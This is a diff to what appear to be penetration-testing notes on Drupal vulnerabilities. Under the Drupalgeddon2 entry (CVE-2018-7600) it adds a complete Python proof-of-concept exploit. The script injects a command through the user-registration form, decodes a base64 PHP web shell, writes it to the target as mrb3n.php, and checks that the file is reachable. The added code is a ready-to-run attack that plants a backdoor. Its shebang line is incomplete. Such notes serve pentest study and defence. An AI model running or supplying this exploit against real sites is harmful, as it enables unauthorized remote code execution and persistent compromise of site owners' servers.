@@ -47,6 +47,33 @@ RewriteBase /
 - **[CVE-2014-3704](https://nvd.nist.gov/vuln/detail/CVE-2014-3704)**, known as **Drupalgeddon**, affects versions 7.0 up to 7.31 and was fixed in version 7.32. This was a pre-authenticated SQL injection flaw that could be used to upload a malicious form or create a new admin user. https://www.exploit-db.com/exploits/34992
 
 - **[CVE-2018-7600](https://nvd.nist.gov/vuln/detail/CVE-2018-7600)**, also known as **Drupalgeddon2**, is a remote code execution vulnerability, which affects versions of Drupal prior to 7.58 and 8.5.1. The vulnerability occurs due to insufficient input sanitization during user registration, allowing system-level commands to be maliciously injected.
+```
+#!/usr/bin/env
+import sys
+import requests
+
+print ('################################################################')
+print ('# Proof-Of-Concept for CVE-2018-7600')
+print ('# by Vitalii Rudnykh')
+print ('# Thanks by AlbinoDrought, RicterZ, FindYanot, CostelSalanders')
+print ('# https://github.com/a2u/CVE-2018-7600')
+print ('################################################################')
+print ('Provided only for educational or information purposes\n')
+
+target = input('Enter target url (example: https://domain.ltd/): ')
+
+proxies = {}
+verify = True
+
+url = target + 'user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax' 
+payload = {'form_id': 'user_register_form', '_drupal_ajax': '1', 'mail[#post_render][]': 'exec', 'mail[#type]': 'markup', 'mail[#markup]': 'echo "PD9waHAgc3lzdGVtKCRfR0VUW2ZlOGVkYmFiYzVjNWM5YjdiNzY0NTA0Y2QyMmIxN2FmXSk7Pz4K" | base64 -d | tee mrb3n.php'}
+
+r = requests.post(url, proxies=proxies, data=payload, verify=verify)
+check = requests.get(target + 'mrb3n.php')
+if check.status_code != 200:
+  sys.exit("Not exploitable")
+print ('\nCheck: '+target+'mrb3n.php')
+```
 
 - **[CVE-2018-7602](https://nvd.nist.gov/vuln/detail/CVE-2018-7602)**, also known as **Drupalgeddon3**, is a remote code execution vulnerability that affects multiple versions of Drupal 7.x and 8.x. This flaw exploits improper validation in the Form API.
 
